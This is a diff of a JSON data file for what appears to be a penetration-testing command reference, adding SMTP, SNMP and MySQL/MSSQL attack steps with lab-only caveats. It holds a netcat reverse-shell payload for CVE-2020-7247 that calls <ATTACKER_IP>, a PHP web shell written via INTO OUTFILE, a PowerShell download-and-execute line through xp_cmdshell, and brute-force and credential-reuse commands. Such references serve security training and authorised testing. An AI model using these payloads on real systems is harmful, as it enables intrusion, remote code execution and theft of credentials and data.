+        "mistake": "firing the exploit at every port 25. Confirm the product and version from the banner first.",
+        "evidence": "the banner and the CVE reference."
+       },
+       "nextStep": "",
+       "notes": "",
+       "tables": [],
+       "service": "smtp",
+       "tags": [
+        "smtp"
+       ]
+      },
+      {
+       "type": "step",
+       "id": "smtp-08",
+       "n": "08",
+       "title": "Trigger CVE-2020-7247",
+       "priority": "Advanced",
+       "priorityRaw": "Advanced",
+       "runOn": "kali",
+       "status": "Documented",
+       "statusRaw": "Documented",
+       "commands": [
+        {
+         "lang": "bash",
+         "code": "python3 cve-2020-7247_exploit.py <TARGET_IP> 25 'rm /tmp/f;mkfifo /tmp/f;cat /tmp/f|/bin/sh -i 2>&1|nc <ATTACKER_IP> <LOCAL_PORT> >/tmp/f'\nnc -lvnp <LOCAL_PORT>"
+        }
+       ],
+       "outputs": [],
+       "fields": {
+        "prereqs": "an unpatched OpenSMTPD and a working exploit script (EDB-48051 / EDB-48140). Only run this against a lab target you own.",
+        "lookFor": "a callback on your listener as the OpenSMTPD service account.",
+        "decision": "shell obtained → capture proof and stop. No callback → the address parser may be patched; do not retry blindly.",
+        "next": "local enumeration.",
+        "mistake": "aiming at a hardened target outside the lab. This is a destructive, version-specific exploit; confirm scope first.",
+        "evidence": "the exploit command, the callback, and `id`."
+       },
+       "nextStep": "",
+       "notes": "",
+       "tables": [],
+       "service": "smtp",
+       "tags": [
+        "smtp"
+       ]
+      }
+     ],
+     "tables": []
+    },
+    {
+     "id": "smtp-decision-tree",
+     "title": "Decision tree",
+     "rawTitle": "Decision tree",
+     "blocks": [
+      {
+       "type": "table",
+       "headers": [
+        "Finding",
+        "Do this",
+        "Do not"
+       ],
+       "rows": [
+        [
+         "Port 25 open",
+         "Banner and `EHLO` (Steps 01-03)",
+         "Start a password brute force"
+        ],
+        [
+         "`VRFY` answers",
+         "Enumerate (Step 04)",
+         "Trust hits without a catch-all probe"
+        ],
+        [
+         "`252` for every name",
+         "Use RCPT with a real domain",
+         "Conclude no users exist"
+        ],
+        [
+         "Open relay",
+         "Record it (Step 05)",
+         "Send bulk mail"
+        ],
+        [
+         "Submission auth works",
+         "Prove one delivery (Step 06)",
+         "Reuse the account for spam"
+        ],
+        [
+         "OpenSMTPD 6.6.1",
+         "CVE-2020-7247 (Steps 07-08)",
+         "Try it on Postfix or Exim"
+        ]
+       ]
+      }
+     ],
+     "tables": []
+    },
+    {
+     "id": "smtp-troubleshooting",
+     "title": "Troubleshooting",
+     "rawTitle": "Troubleshooting",
+     "blocks": [
+      {
+       "type": "table",
+       "headers": [
+        "Symptom",
+        "Cause",
+        "Fix"
+       ],
+       "rows": [
+        [
+         "Banner never arrives",
+         "Port filtered or wrong TLS mode",
+         "Try `465` with `-tls-on-connect`"
+        ],
+        [
+         "`VRFY` returns `252`",
+         "Server refuses to confirm",
+         "Use `RCPT TO` with a known domain"
+        ],
+        [
+         "Every recipient accepted",
+         "Catch-all mailbox",
+         "Compare a random address, then stop"
+        ],
+        [
+         "`swaks` TLS error",
+         "Self-signed or old cipher",
+         "Add `--tls-verify` off, or test port 25 first"
+        ],
+        [
+         "AUTH fails on 587",
+         "Wrong auth mechanism",
+         "Try `PLAIN`, `LOGIN`, or `CRAM-MD5`"
+        ]
+       ]
+      }
+     ],
+     "tables": []
+    },
+    {
+     "id": "smtp-evidence",
+     "title": "Evidence",
+     "rawTitle": "Evidence",
+     "blocks": [
+      {
+       "type": "ul",
+       "items": [
+        "The banner and version that identify the MTA.",
+        "The MX, SPF, and DMARC records.",
+        "The username-oracle responses and the catch-all probe.",
+        "The relay or spoof transaction with its message headers.",
+        "For the RCE: the version, exploit command, callback, and `id` output."
+       ]
+      }
+     ],
+     "tables": []
+    },
+    {
+     "id": "smtp-references",
+     "title": "References",
+     "rawTitle": "References",
+     "blocks": [
+      {
+       "type": "ul",
+       "items": [
+        "`man smtp-user-enum`, `swaks --help`.",
+        "OpenSMTPD CVE-2020-7247:"
+       ]
+      }
+     ],
+     "tables": []
+    },
+    {
+     "id": "smtp-verification-note",
+     "title": "Verification note",
+     "rawTitle": "Verification note",
+     "blocks": [
+      {
+       "type": "p",
+       "text": "Commands were adapted from the private lotus-vault field notes and checked against the locally installed `swaks` and `smtp-user-enum`. No mail server was contacted, so every step is **Documented**. The OpenSMTPD exploit is marked **Advanced** and must only be used against an authorised lab target."
+      }
+     ],
+     "tables": []
+    }
+   ],
+   "stepCount": 8,
+   "commandCount": 9
+  },
+  {
+   "slug": "snmp",
+   "title": "SNMP — Complete Command Reference",
+   "navTitle": "",
+   "icon": "📊",
+   "sector": "network",
+   "group": "network",
+   "groupLabel": "Network Services",
+   "kind": "service",
+   "order": 70,
+   "reviewed": "2026-12-05",
+   "tags": [
+    "snmp"
+   ],
+   "description": "SNMP is a read-only inventory protocol with a weak shared secret. One valid community string can hand over hostnames, users, processes, installed software, interfaces and routes — often enough to plan the next move without touching the target. UDP 161 is also the service most often left out of a TCP-only scan.",
+   "intro": [],
+   "sections": [
+    {
+     "id": "snmp-detect-snmp",
+     "title": "Detect SNMP",
+     "rawTitle": "Detect SNMP",
+     "blocks": [
+      {
+       "type": "step",
+       "id": "snmp-01",
+       "n": "01",
+       "title": "Find the agent on UDP 161",
+       "priority": "Core",
+       "priorityRaw": "Core",
+       "runOn": "kali",
+       "status": "Documented",
+       "statusRaw": "Documented",
+       "commands": [
+        {
+         "lang": "bash",
+         "code": "sudo nmap -sU -p161 --script snmp-info <TARGET_IP>\nsudo nmap -sU -p161,162 -sV <TARGET_IP>"
+        }
+       ],
+       "outputs": [],
+       "fields": {
+        "lookFor": "`161/udp open` and an SNMP version or sysDescr in the script output.",
+        "decision": "open → Step 02. `open|filtered` → send a real query in Step 02; UDP scans are unreliable through firewalls.",
+        "next": "Step 02.",
+        "mistake": "scanning UDP through a SOCKS proxy. SOCKS carries TCP only; run the scan from the pivot.",
+        "evidence": "the nmap UDP result and the responding version."
        },
        "nextStep": "",
        "notes": "",
@@ -7961,37 +8630,466 @@
      "tables": []
     },
     {
-     "id": "other-services-databases",
-     "title": "Databases",
-     "rawTitle": "D. Databases",
+     "id": "snmp-anonymous-access",
+     "title": "Anonymous access",
+     "rawTitle": "Anonymous access",
      "blocks": [
       {
        "type": "step",
-       "id": "other-services-07",
-       "n": "07",
-       "title": "MySQL",
+       "id": "snmp-02",
+       "n": "02",
+       "title": "Guess the community string",
        "priority": "Core",
        "priorityRaw": "Core",
        "runOn": "kali",
-       "status": "Syntax Checked",
-       "statusRaw": "Syntax Checked",
+       "status": "Documented",
+       "statusRaw": "Documented",
        "commands": [
         {
          "lang": "bash",
-         "code": "mysql -h <TARGET_IP> -u <USERNAME> -p"
-        },
-        {
-         "lang": "sql",
-         "code": "# once in the MySQL prompt\nSELECT user,host FROM mysql.user;\nSHOW DATABASES;\nSELECT LOAD_FILE('/etc/passwd');"
+         "code": "onesixtyone -c /usr/share/seclists/Discovery/SNMP/snmp.txt <TARGET_IP>\nonesixtyone -c <WORDLIST> <TARGET_IP>\nbraa <COMMUNITY>@<TARGET_IP>:.1.3.6.*"
         }
        ],
        "outputs": [],
        "fields": {
-        "lookFor": "passwordless `root@%`, application databases with credentials, `FILE` privilege.",
-        "decision": "`LOAD_FILE` works → read files as the DB user. `FILE` denied → look for credentials in the app's config instead.",
-        "next": "reuse database credentials on SSH/other services.",
-        "mistake": "forgetting `-h`. Without it mysql tries the local socket and fails confusingly.",
-        "evidence": "the login, `SHOW DATABASES`, and the file read."
+        "lookFor": "`[<TARGET_IP>]` lines naming a working community string.",
+        "decision": "a string answers → Step 03. No answer → the agent may only accept a specific source address; try from the pivot.",
+        "next": "Step 03.",
+        "mistake": "trying only `public`. `private`, `internal`, `cisco`, `manager`, and the organisation name are all common.",
+        "evidence": "the working community string (redact it in a shared report) and the responses."
+       },
+       "nextStep": "",
+       "notes": "",
+       "tables": [],
+       "service": "snmp",
+       "tags": [
+        "snmp"
+       ]
+      },
+      {
+       "type": "step",
+       "id": "snmp-03",
+       "n": "03",
+       "title": "Walk the whole tree",
+       "priority": "Core",
+       "priorityRaw": "Core",
+       "runOn": "kali",
+       "status": "Documented",
+       "statusRaw": "Documented",
+       "commands": [
+        {
+         "lang": "bash",
+         "code": "snmpwalk -v2c -c <COMMUNITY> <TARGET_IP>\nsnmpwalk -v2c -c <COMMUNITY> <TARGET_IP> 1.3.6.1.2.1.1"
+        }
+       ],
+       "outputs": [],
+       "fields": {
+        "lookFor": "a long OID dump rather than a timeout, starting with the system group.",
+        "decision": "data returns → Step 04. Timeout with a string that `onesixtyone` accepted → ACL or SNMPv3-only; try from another host.",
+        "next": "Step 04.",
+        "mistake": "dumping the whole tree into the terminal and losing the useful lines. Redirect to a file and grep it.",
+        "evidence": "the saved walk file and the community string used."
+       },
+       "nextStep": "",
+       "notes": "",
+       "tables": [],
+       "service": "snmp",
+       "tags": [
+        "snmp"
+       ]
+      }
+     ],
+     "tables": []
+    },
+    {
+     "id": "snmp-enumerate",
+     "title": "Enumerate",
+     "rawTitle": "Enumerate",
+     "blocks": [
+      {
+       "type": "step",
+       "id": "snmp-04",
+       "n": "04",
+       "title": "Read the system group",
+       "priority": "Core",
+       "priorityRaw": "Core",
+       "runOn": "kali",
+       "status": "Documented",
+       "statusRaw": "Documented",
+       "commands": [
+        {
+         "lang": "bash",
+         "code": "snmpwalk -v2c -c <COMMUNITY> <TARGET_IP> 1.3.6.1.2.1.1\nsnmpget -v2c -c <COMMUNITY> <TARGET_IP> 1.3.6.1.2.1.1.1.0\nsnmpget -v2c -c <COMMUNITY> <TARGET_IP> 1.3.6.1.2.1.1.5.0"
+        }
+       ],
+       "outputs": [],
+       "fields": {
+        "lookFor": "`sysDescr` (OS and kernel), `sysName` (hostname), `sysContact`, `sysLocation`, and uptime.",
+        "decision": "the hostname or OS matches a known box → record it and move to Step 05. A version with a public CVE → check it before anything else.",
+        "next": "Step 05.",
+        "mistake": "ignoring `sysContact` and `sysLocation`. They often contain a real name, email, or building that feeds username guessing.",
+        "evidence": "the five system-group values."
+       },
+       "nextStep": "",
+       "notes": "",
+       "tables": [],
+       "service": "snmp",
+       "tags": [
+        "snmp"
+       ]
+      },
+      {
+       "type": "step",
+       "id": "snmp-05",
+       "n": "05",
+       "title": "Read processes and installed software",
+       "priority": "Core",
+       "priorityRaw": "Core",
+       "runOn": "kali",
+       "status": "Documented",
+       "statusRaw": "Documented",
+       "commands": [
+        {
+         "lang": "bash",
+         "code": "snmpwalk -v2c -c <COMMUNITY> <TARGET_IP> 1.3.6.1.2.1.25.4.2.1.2\nsnmpwalk -v2c -c <COMMUNITY> <TARGET_IP> 1.3.6.1.2.1.25.6.3.1.2\nsnmpwalk -v2c -c <COMMUNITY> <TARGET_IP> 1.3.6.1.2.1.25.4.2.1.4"
+        }
+       ],
+       "outputs": [],
+       "fields": {
+        "lookFor": "a database, web server, backup agent, or remote-access tool running as a service; installed packages with versions.",
+        "decision": "an old service with a known exploit → research it. A service running as a privileged account → local escalation target.",
+        "next": "Step 06.",
+        "mistake": "reading only the process names. The command line and installed-version OIDs are where the exploitable detail is.",
+        "evidence": "the process list and the package versions."
+       },
+       "nextStep": "",
+       "notes": "",
+       "tables": [],
+       "service": "snmp",
+       "tags": [
+        "snmp"
+       ]
+      },
+      {
+       "type": "step",
+       "id": "snmp-06",
+       "n": "06",
+       "title": "Map interfaces, routes, and neighbours",
+       "priority": "Conditional",
+       "priorityRaw": "Conditional",
+       "runOn": "kali",
+       "status": "Documented",
+       "statusRaw": "Documented",
+       "commands": [
+        {
+         "lang": "bash",
+         "code": "snmpwalk -v2c -c <COMMUNITY> <TARGET_IP> 1.3.6.1.2.1.2.2.1.2\nsnmpwalk -v2c -c <COMMUNITY> <TARGET_IP> 1.3.6.1.2.1.4.20.1.1\nsnmpwalk -v2c -c <COMMUNITY> <TARGET_IP> 1.3.6.1.2.1.4.21.1.1\nsnmpwalk -v2c -c <COMMUNITY> <TARGET_IP> 1.3.6.1.2.1.4.22.1.2"
+        }
+       ],
+       "outputs": [],
+       "fields": {
+        "lookFor": "a second NIC on an internal subnet, routes to networks you have not seen, and ARP entries naming live neighbours.",
+        "decision": "an internal subnet appears → that is a pivot target. A neighbour hostname appears → add it to the scan list.",
+        "next": "Step 07 or the Tunneling page.",
+        "mistake": "assuming the target has one interface. Dual-homed servers are exactly why SNMP is worth the query.",
+        "evidence": "the interface, route, and ARP tables."
+       },
+       "nextStep": "",
+       "notes": "",
+       "tables": [],
+       "service": "snmp",
+       "tags": [
+        "snmp"
+       ]
+      },
+      {
+       "type": "step",
+       "id": "snmp-07",
+       "n": "07",
+       "title": "Read vendor and host OIDs",
+       "priority": "Conditional",
+       "priorityRaw": "Conditional",
+       "runOn": "kali",
+       "status": "Documented",
+       "statusRaw": "Documented",
+       "commands": [
+        {
+         "lang": "bash",
+         "code": "snmpwalk -v2c -c <COMMUNITY> <TARGET_IP> 1.3.6.1.4.1\nsnmpwalk -v2c -c <COMMUNITY> <TARGET_IP> 1.3.6.1.4.1.77.1.2.25\nsnmpwalk -v2c -c <COMMUNITY> <TARGET_IP> 1.3.6.1.4.1.77.1.4.1.0"
+        }
+       ],
+       "outputs": [],
+       "fields": {
+        "lookFor": "vendor-specific model and firmware strings, Windows usernames, and share names.",
+        "decision": "usernames appear → use them for spraying (Passwords page). A firmware version appears → search for a default credential or CVE.",
+        "next": "Step 08.",
+        "mistake": "walking the entire `1.3.6.1.4.1` subtree on a large device; it can take minutes. Start with the vendor OID you identified in `sysDescr`.",
+        "evidence": "the vendor string and any user or share names."
+       },
+       "nextStep": "",
+       "notes": "",
+       "tables": [],
+       "service": "snmp",
+       "tags": [
+        "snmp"
+       ]
+      },
+      {
+       "type": "step",
+       "id": "snmp-08",
+       "n": "08",
+       "title": "Turn SNMP data into access",
+       "priority": "Conditional",
+       "priorityRaw": "Conditional",
+       "runOn": "kali",
+       "status": "Documented",
+       "statusRaw": "Documented",
+       "commands": [
+        {
+         "lang": "bash",
+         "code": "nxc smb <TARGET_IP> -u <USERNAME> -p '<PASSWORD>'\nnxc ssh <TARGET_IP> -u <USERNAME> -p '<PASSWORD>'\nsnmpwalk -v2c -c <COMMUNITY> <TARGET_IP> 1.3.6.1.2.1.25.6.3.1.2 | grep -iE \"ssh|vpn|backup|db\""
+        }
+       ],
+       "outputs": [],
+       "fields": {
+        "lookFor": "a credential or username lifted from `sysContact`, a process command line, or an installed application that also works on SSH/SMB.",
+        "decision": "login works → you have a foothold; move to local enumeration. Nothing works → keep the inventory as reconnaissance and move on.",
+        "next": "the relevant service page.",
+        "mistake": "treating SNMP as read-only and stopping. The inventory is the input to credential reuse, not the end.",
+        "evidence": "the source OID, the credential, and the service it opened."
+       },
+       "nextStep": "",
+       "notes": "",
+       "tables": [],
+       "service": "snmp",
+       "tags": [
+        "snmp"
+       ]
+      }
+     ],
+     "tables": []
+    },
+    {
+     "id": "snmp-decision-tree",
+     "title": "Decision tree",
+     "rawTitle": "Decision tree",
+     "blocks": [
+      {
+       "type": "table",
+       "headers": [
+        "Finding",
+        "Do this",
+        "Do not"
+       ],
+       "rows": [
+        [
+         "161/udp open",
+         "Guess a community (Step 02)",
+         "Scan UDP through SOCKS"
+        ],
+        [
+         "A community answers",
+         "Walk the tree (Step 03)",
+         "Stop at `public`"
+        ],
+        [
+         "`sysDescr` returns a version",
+         "Check it for a CVE (Step 04)",
+         "Assume the device is patched"
+        ],
+        [
+         "Process list shows a backup agent",
+         "Look for its config or credentials (Step 05)",
+         "Ignore command-line OIDs"
+        ],
+        [
+         "A second subnet appears",
+         "Pivot (Step 06)",
+         "Keep scanning only the first subnet"
+        ],
+        [
+         "Usernames appear",
+         "Spray carefully (Step 08)",
+         "Lock out the accounts"
+        ]
+       ]
+      }
+     ],
+     "tables": []
+    },
+    {
+     "id": "snmp-troubleshooting",
+     "title": "Troubleshooting",
+     "rawTitle": "Troubleshooting",
+     "blocks": [
+      {
+       "type": "table",
+       "headers": [
+        "Symptom",
+        "Cause",
+        "Fix"
+       ],
+       "rows": [
+        [
+         "`Timeout: No Response`",
+         "Wrong community, ACL, or UDP filtered",
+         "Try from the pivot; confirm with `onesixtyone`"
+        ],
+        [
+         "`onesixtyone` finds a string but `snmpwalk` times out",
+         "Source-address ACL",
+         "Run the walk from the same host as the scan"
+        ],
+        [
+         "Only the system group returns",
+         "Agent restricts the view",
+         "Try vendor OIDs; some devices expose little"
+        ],
+        [
+         "UDP scan shows `open",
+         "filtered`",
+         "No response to the probe",
+         "Send a real `snmpget` instead"
+        ]
+       ]
+      }
+     ],
+     "tables": []
+    },
+    {
+     "id": "snmp-evidence",
+     "title": "Evidence",
+     "rawTitle": "Evidence",
+     "blocks": [
+      {
+       "type": "ul",
+       "items": [
+        "The working community string and the host that answered.",
+        "`sysDescr`, `sysName`, `sysContact`, and `sysLocation`.",
+        "The process and package inventory.",
+        "Interface, route, and ARP tables showing a second network.",
+        "Any username or credential and the service it opened."
+       ]
+      }
+     ],
+     "tables": []
+    },
+    {
+     "id": "snmp-references",
+     "title": "References",
+     "rawTitle": "References",
+     "blocks": [
+      {
+       "type": "ul",
+       "items": [
+        "`man snmpwalk`, `man onesixtyone`, `man braa`.",
+        "HackTricks, SNMP pentesting:"
+       ]
+      }
+     ],
+     "tables": []
+    },
+    {
+     "id": "snmp-verification-note",
+     "title": "Verification note",
+     "rawTitle": "Verification note",
+     "blocks": [
+      {
+       "type": "p",
+       "text": "Commands were adapted from the private lotus-vault field notes and checked against the local `snmpwalk`, `onesixtyone`, and `braa` help output. No agent was queried, so every step is **Documented**. UDP reachability is environment dependent; a TCP-only pivot cannot carry these queries."
+      }
+     ],
+     "tables": []
+    }
+   ],
+   "stepCount": 8,
+   "commandCount": 8
+  },
+  {
+   "slug": "databases",
+   "title": "Databases — MySQL, MSSQL & PostgreSQL",
+   "navTitle": "",
+   "icon": "🗄️",
+   "sector": "network",
+   "group": "network",
+   "groupLabel": "Network Services",
+   "kind": "service",
+   "order": 80,
+   "reviewed": "2026-12-05",
+   "tags": [
+    "databases"
+   ],
+   "description": "three database engines, one page, because the exam question is always the same: can I log in, what can this account read, and can it run a command? MySQL, MSSQL and PostgreSQL each have a different default, a different file-read primitive, and a different route from query to shell.",
+   "intro": [],
+   "sections": [
+    {
+     "id": "databases-detect-databases",
+     "title": "Detect databases",
+     "rawTitle": "Detect databases",
+     "blocks": [
+      {
+       "type": "step",
+       "id": "databases-01",
+       "n": "01",
+       "title": "Fingerprint the database ports",
+       "priority": "Core",
+       "priorityRaw": "Core",
+       "runOn": "kali",
+       "status": "Documented",
+       "statusRaw": "Documented",
+       "commands": [
+        {
+         "lang": "bash",
+         "code": "nmap -Pn -sV -p1433,3306,5432 <TARGET_IP>\nnmap -p1433 --script ms-sql-info,ms-sql-empty-password <TARGET_IP>\nnmap -p3306 --script mysql-info,mysql-empty-password <TARGET_IP>\nnmap -p5432 --script pgsql-brute --script-args userdb=<USERLIST>,passdb=<WORDLIST> <TARGET_IP>"
+        }
+       ],
+       "outputs": [],
+       "fields": {
+        "lookFor": "the engine and version, default-instance names, and an empty-password result.",
+        "decision": "3306 → Step 02. 1433 → Step 06. 5432 → Step 10.",
+        "next": "the matching engine section.",
+        "mistake": "scanning only the default port. MSSQL named instances live on dynamic ports; use `-p-` after the first sweep.",
+        "evidence": "the version banner and any default-credential hit."
+       },
+       "nextStep": "",
+       "notes": "",
+       "tables": [],
+       "service": "postgres",
+       "tags": [
+        "postgres"
+       ]
+      }
+     ],
+     "tables": []
+    },
+    {
+     "id": "databases-mysql",
+     "title": "MySQL",
+     "rawTitle": "MySQL",
+     "blocks": [
+      {
+       "type": "step",
+       "id": "databases-02",
+       "n": "02",
+       "title": "Try anonymous and default logins",
+       "priority": "Core",
+       "priorityRaw": "Core",
+       "runOn": "kali",
+       "status": "Documented",
+       "statusRaw": "Documented",
+       "commands": [
+        {
+         "lang": "bash",
+         "code": "mysql -u root -h <TARGET_IP>\nmysql -u root --password= -h <TARGET_IP>\nmysql -u root -p -h <TARGET_IP>"
+        }
+       ],
+       "outputs": [],
+       "fields": {
+        "lookFor": "a prompt without a password, or `Access denied` that tells you the account exists.",
+        "decision": "login succeeds → Step 03. `Access denied` with `root@localhost` only → you need a local account or a config file.",
+        "next": "Step 03.",
+        "mistake": "omitting `-h`. Without it the client tries the local socket and the error has nothing to do with the target.",
+        "evidence": "the login result and the account/host pair it accepted."
        },
        "nextStep": "",
        "notes": "",
@@ -8003,31 +9101,279 @@
       },
       {
        "type": "step",
-       "id": "other-services-08",
-       "n": "08",
-       "title": "MSSQL",
+       "id": "databases-03",
+       "n": "03",
+       "title": "Enumerate with the account you have",
        "priority": "Core",
        "priorityRaw": "Core",
        "runOn": "kali",
-       "status": "Syntax Checked",
-       "statusRaw": "Syntax Checked",
+       "status": "Documented",
+       "statusRaw": "Documented",
        "commands": [
         {
          "lang": "bash",
-         "code": "impacket-mssqlclient <DOMAIN>/<USERNAME>:<PASSWORD>@<TARGET_IP> -windows-auth"
+         "code": "mysql -u <USERNAME> -p'<PASSWORD>' -h <TARGET_IP> -e \"SHOW DATABASES;\"\nmysql -u <USERNAME> -p'<PASSWORD>' -h <TARGET_IP> -e \"SELECT @@version, user();\"\nmysql -u <USERNAME> -p'<PASSWORD>' -h <TARGET_IP> -e \"SELECT user, host, plugin, authentication_string FROM mysql.user;\""
         },
         {
-         "lang": "text",
-         "code": "# once in the mssqlclient prompt\nSELECT @@version;\nenable_xp_cmdshell\nxp_cmdshell whoami"
+         "lang": "sql",
+         "code": "SHOW DATABASES;\nUSE <DATABASE>;\nSHOW TABLES;\nDESCRIBE users;\nSELECT * FROM users LIMIT 10;\nSHOW GRANTS;\nSELECT @@datadir, @@version_compile_os, @@hostname;"
         }
        ],
        "outputs": [],
        "fields": {
-        "lookFor": "`sysadmin` role and a working `xp_cmdshell`.",
-        "decision": "`xp_cmdshell` disabled and you are sysadmin → `enable_xp_cmdshell`. Not sysadmin → check `EXECUTE AS LOGIN` impersonation.",
-        "next": "OS command execution as the SQL service account.",
-        "mistake": "omitting `-windows-auth` against a domain-joined instance — it then tries SQL auth and fails.",
-        "evidence": "the version, the role, and the command output."
+        "lookFor": "application schemas, password hashes in `mysql.user`, and `FILE` or `SUPER` in `SHOW GRANTS`.",
+        "decision": "`FILE` privilege → Step 04. Credentials in an application table → reuse them against SSH or the app.",
+        "next": "Step 04 or credential reuse.",
+        "mistake": "stopping at `SHOW DATABASES`. The value is in the application tables and the grants.",
+        "evidence": "the schema list, the user/hash rows, and the grant output."
+       },
+       "nextStep": "",
+       "notes": "",
+       "tables": [],
+       "service": "mysql",
+       "tags": [
+        "mysql"
+       ]
+      },
+      {
+       "type": "step",
+       "id": "databases-04",
+       "n": "04",
+       "title": "Read and write files as the database user",
+       "priority": "Conditional",
+       "priorityRaw": "Conditional",
+       "runOn": "kali",
+       "status": "Documented",
+       "statusRaw": "Documented",
+       "commands": [
+        {
+         "lang": "sql",
+         "code": "SHOW VARIABLES LIKE 'secure_file_priv';\nSELECT LOAD_FILE('/etc/passwd');\nSELECT LOAD_FILE('/var/www/html/config.php');\nSELECT '<?php system($_GET[\"c\"]); ?>' INTO OUTFILE '/var/www/html/cmd.php';"
+        }
+       ],
+       "outputs": [],
+       "fields": {
+        "lookFor": "`secure_file_priv` empty (any path), a readable `/etc/passwd`, or an application config with database credentials.",
+        "decision": "`LOAD_FILE` works → read configs and keys. `secure_file_priv` set to a directory → only that directory is readable or writable.",
+        "next": "Step 05.",
+        "mistake": "assuming `LOAD_FILE` needs `FILE` only. It also needs the server process to be able to read the path, and `secure_file_priv` must allow it.",
+        "evidence": "the variable value and the file content you recovered."
+       },
+       "nextStep": "",
+       "notes": "",
+       "tables": [],
+       "service": "mysql",
+       "tags": [
+        "mysql"
+       ]
+      },
+      {
+       "type": "step",
+       "id": "databases-05",
+       "n": "05",
+       "title": "Dump, crack, and reuse",
+       "priority": "Conditional",
+       "priorityRaw": "Conditional",
+       "runOn": "kali",
+       "status": "Documented",
+       "statusRaw": "Documented",
+       "commands": [
+        {
+         "lang": "bash",
+         "code": "mysqldump -u <USERNAME> -p'<PASSWORD>' -h <TARGET_IP> --all-databases --routines --triggers > dump.sql\nmysql -u <USERNAME> -p'<PASSWORD>' -h <TARGET_IP> < dump.sql\nhydra -l root -P <WORDLIST> <TARGET_IP> mysql\nhydra -L <USERLIST> -P <WORDLIST> <TARGET_IP> mysql\ngrep -Eria \"DB_|mysql|password\" /var/www/ 2>/dev/null"
+        }
+       ],
+       "outputs": [],
+       "fields": {
+        "lookFor": "a full dump, a password that also works on SSH, or connection strings in a webroot.",
+        "decision": "dump obtained → search it for hashes and credentials. A credential works elsewhere → move to that service.",
+        "next": "the Passwords or SSH page.",
+        "mistake": "cracking every hash before checking whether the plaintext is sitting in a config file.",
+        "evidence": "the dump filename, the credential source, and the service it opened."
+       },
+       "nextStep": "",
+       "notes": "",
+       "tables": [],
+       "service": "mysql",
+       "tags": [
+        "mysql"
+       ]
+      }
+     ],
+     "tables": []
+    },
+    {
+     "id": "databases-mssql",
+     "title": "MSSQL",
+     "rawTitle": "MSSQL",
+     "blocks": [
+      {
+       "type": "step",
+       "id": "databases-06",
+       "n": "06",
+       "title": "Fingerprint MSSQL and test the SA default",
+       "priority": "Core",
+       "priorityRaw": "Core",
+       "runOn": "kali",
+       "status": "Documented",
+       "statusRaw": "Documented",
+       "commands": [
+        {
+         "lang": "bash",
+         "code": "nmap -p1433 --script ms-sql-info,ms-sql-empty-password <TARGET_IP>\nimpacket-mssqlclient <DOMAIN>/<USERNAME>:'<PASSWORD>'@<TARGET_IP> -windows-auth\nsqsh -S <TARGET_IP> -U <USERNAME> -P '<PASSWORD>' -h\nsqlcmd -S <TARGET_IP> -U <USERNAME> -P '<PASSWORD>'"
+        }
+       ],
+       "outputs": [],
+       "fields": {
+        "lookFor": "the instance name, version, and a successful login as `sa` or a domain account.",
+        "decision": "login works → Step 07. `Login failed` → try SQL authentication without `-windows-auth`, then local accounts.",
+        "next": "Step 07.",
+        "mistake": "using `-windows-auth` against an instance that only accepts SQL logins, or the reverse.",
+        "evidence": "the instance info and the accepted login."
+       },
+       "nextStep": "",
+       "notes": "",
+       "tables": [],
+       "service": "mssql",
+       "tags": [
+        "mssql"
+       ]
+      },
+      {
+       "type": "step",
+       "id": "databases-07",
+       "n": "07",
+       "title": "Enumerate role, databases, and permissions",
+       "priority": "Core",
+       "priorityRaw": "Core",
+       "runOn": "kali",
+       "status": "Documented",
+       "statusRaw": "Documented",
+       "commands": [
+        {
+         "lang": "sql",
+         "code": "SELECT @@version;\nSELECT SYSTEM_USER;\nSELECT IS_SRVROLEMEMBER('sysadmin');\nSELECT name FROM master.dbo.sysdatabases;\nSELECT * FROM fn_my_permissions(NULL, 'SERVER');"
+        },
+        {
+         "lang": "sql",
+         "code": "USE <DATABASE>;\nSELECT table_name FROM INFORMATION_SCHEMA.TABLES;\nSELECT * FROM users;"
+        }
+       ],
+       "outputs": [],
+       "fields": {
+        "lookFor": "`1` from `IS_SRVROLEMEMBER`, application tables with credentials, and server-level permissions.",
+        "decision": "sysadmin → Step 08. Not sysadmin → Step 09 (impersonation and linked servers).",
+        "next": "Step 08 or Step 09.",
+        "mistake": "assuming a valid login is sysadmin. The role check decides which exploit path exists.",
+        "evidence": "the version, role result, database list, and any credential rows."
+       },
+       "nextStep": "",
+       "notes": "",
+       "tables": [],
+       "service": "mssql",
+       "tags": [
+        "mssql"
+       ]
+      },
+      {
+       "type": "step",
+       "id": "databases-08",
+       "n": "08",
+       "title": "Enable xp_cmdshell",
+       "priority": "Core",
+       "priorityRaw": "Core",
+       "runOn": "kali",
+       "status": "Documented",
+       "statusRaw": "Documented",
+       "commands": [
+        {
+         "lang": "sql",
+         "code": "EXEC sp_configure 'show advanced options', 1; RECONFIGURE;\nEXEC sp_configure 'xp_cmdshell', 1; RECONFIGURE;\nEXEC xp_cmdshell 'whoami';\nEXEC xp_cmdshell 'powershell -c IEX(New-Object Net.WebClient).DownloadString(\"http://<ATTACKER_IP>/rev.ps1\")';"
+        },
+        {
+         "lang": "text",
+         "code": "# inside impacket-mssqlclient\nenable_xp_cmdshell\nxp_cmdshell whoami"
+        }
+       ],
+       "outputs": [],
+       "fields": {
+        "lookFor": "a command result under the SQL service account, usually `NT SERVICE\\MSSQLSERVER`.",
+        "decision": "command execution → capture proof and enumerate locally. `xp_cmdshell` blocked by policy → Step 09 or the OLE write path.",
+        "next": "local privilege escalation.",
+        "mistake": "enabling the procedure and expecting SYSTEM. The service account is privileged but not SYSTEM; escalate from there.",
+        "evidence": "the `whoami` output and the exact commands that enabled the feature."
+       },
+       "nextStep": "",
+       "notes": "",
+       "tables": [],
+       "service": "mssql",
+       "tags": [
+        "mssql"
+       ]
+      },
+      {
+       "type": "step",
+       "id": "databases-09",
+       "n": "09",
+       "title": "Impersonate or pivot through a linked server",
+       "priority": "Advanced",
+       "priorityRaw": "Advanced",
+       "runOn": "kali",
+       "status": "Documented",
+       "statusRaw": "Documented",
+       "commands": [
+        {
+         "lang": "sql",
+         "code": "SELECT DISTINCT b.name FROM sys.server_permissions a\nJOIN sys.server_principals b ON a.grantor_principal_id = b.principal_id\nWHERE a.permission_name = 'IMPERSONATE';\nEXECUTE AS LOGIN = 'sa';\nSELECT SYSTEM_USER;\nREVERT;"
+        },
+        {
+         "lang": "sql",
+         "code": "SELECT srvname, isremote FROM sysservers;\nSELECT name, is_linked FROM sys.servers;\nEXECUTE('select @@servername, system_user, is_srvrolemember(''sysadmin'')') AT [<TARGET_HOST>];\nEXECUTE('EXEC xp_cmdshell ''whoami''') AT [<TARGET_HOST>];"
+        }
+       ],
+       "outputs": [],
+       "fields": {
